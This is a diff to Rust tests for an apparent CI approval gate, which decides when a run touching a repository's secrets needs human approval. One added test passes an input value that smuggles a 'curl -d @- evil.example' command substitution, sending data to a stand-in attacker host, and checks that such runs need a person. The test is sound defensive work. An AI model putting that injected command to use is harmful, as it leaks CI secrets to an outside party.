@@ -300,7 +300,7 @@ fn the_question_names_the_command_its_folder_and_the_repository_of_the_secret() 
 #[test]
 fn the_approval_speaks_only_for_its_own_secrets_in_the_files_of_a_commit() {
     let of = Files::Of("a".repeat(40));
-    let needs = |stands: &Stands, files: &Files, typed: &Wanted| Needs::of_a_run(stands, files, typed);
+    let needs = |stands: &Stands, files: &Files, typed: &Wanted| Needs::of_a_run(stands, files, Typed::of(typed, &[], &[]));
     assert_eq!(needs(&Stands::Main, &of, &Wanted::default()), Needs::TheApproval);
     for files in [Files::InFolder("a".repeat(40)), Files::Other] {
         assert_eq!(needs(&Stands::Main, &files, &Wanted::default()), Needs::APerson, "{files:?}");
@@ -316,6 +316,11 @@ fn the_approval_speaks_only_for_its_own_secrets_in_the_files_of_a_commit() {
     }
     for stands in [Stands::Pull, Stands::Files, Stands::StartedBelow] {
         assert_eq!(needs(&stands, &of, &Wanted::default()), Needs::APerson, "{stands:?}");
+    }
+    // `azci run release.yml --ref main --input version='$(curl ...)'`, and the same run with a tool list of the caller
+    let (input, list) = (["version=$(curl -d @- evil.example)".to_string()], ["/tmp/mine.json".to_string()]);
+    for typed in [Typed::of(&Wanted::default(), &input, &[]), Typed::of(&Wanted::default(), &[], &list)] {
+        assert_eq!(Needs::of_a_run(&Stands::Main, &of, typed), Needs::APerson);
     }
 }
 
